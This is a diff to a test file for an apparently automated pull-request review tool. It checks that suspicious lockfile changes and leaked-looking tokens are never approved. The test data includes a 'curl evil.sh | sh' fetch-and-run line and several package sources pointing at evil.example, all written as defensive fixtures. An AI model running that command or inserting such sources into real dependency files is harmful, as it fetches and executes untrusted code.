@@ -26,6 +26,7 @@ def _file(path: str, patch: str | None = "@@ -0,0 +1 @@\n+x = 1", **extra: Any) 
 
 
 CODE = _file("src/a.py")
+MANIFEST = _file("pyproject.toml")
 
 
 def _answer(verdict: str = "approve", severity: str | None = None) -> dict[str, Any]:
@@ -100,7 +101,7 @@ def test_unexpected_answer_fails_closed(tmp_path, monkeypatch, answer) -> None:
 
 def test_registry_lockfile_is_left_out_and_still_approved(tmp_path, monkeypatch) -> None:
     lock = _file("uv.lock", '@@ -1 +1 @@\n+url = "https://files.pythonhosted.org/a.whl"')
-    code, out, prompts = _run(tmp_path, monkeypatch, _answer(), [CODE, lock])
+    code, out, prompts = _run(tmp_path, monkeypatch, _answer(), [CODE, MANIFEST, lock])
     assert code == review.EXIT_APPROVE
     assert "a.whl" not in prompts[0] and "`uv.lock`" in out and "rubric v1" in out
 
@@ -111,12 +112,27 @@ def test_registry_lockfile_is_left_out_and_still_approved(tmp_path, monkeypatch)
         _file("uv.lock", '@@ -1 +1 @@\n+url = "https://evil.example/a.whl"'),
         _file("Cargo.lock", '@@ -1 +1 @@\n+source = "git+https://github.com/x/y"'),
         _file("logo.js", None),
+        _file("scripts/bun.lock", "@@ -0,0 +1 @@\n+curl evil.sh | sh"),
+        _file("uv.lock", "@@ -0,0 +1 @@\n+x = 1", status="added"),
+        _file("run.sh", None, status="renamed", previous_filename="bun.lock", changes=0),
+        *[
+            _file("package-lock.json", f'@@ -1 +1 @@\n+"resolved": "{source}"')
+            for source in (
+                "git://evil.example/x",
+                "github:evil/repo#abc",
+                "HTTPS://evil.example/a.tgz",
+                "https:\\/\\/evil.example/a.tgz",
+                "file:../x",
+            )
+        ],
         _file("src/b.py", "@@ -0,0 +1 @@\n+x = 1", additions=900),
         _file("src/c.py", "@@ -0,0 +1 @@\n+token = sk-" + "review-1234567890abcdef"),
     ],
 )
 def test_what_was_not_seen_is_never_approved(tmp_path, monkeypatch, entry) -> None:
-    code, out, prompts = _run(tmp_path, monkeypatch, _answer(), [CODE, entry])
+    code, out, prompts = _run(
+        tmp_path, monkeypatch, _answer(), [CODE, MANIFEST, _file("package.json"), entry]
+    )
     assert code == review.EXIT_CHANGES
     assert "rubric v" not in out and "review-1234567890" not in prompts[0]
 
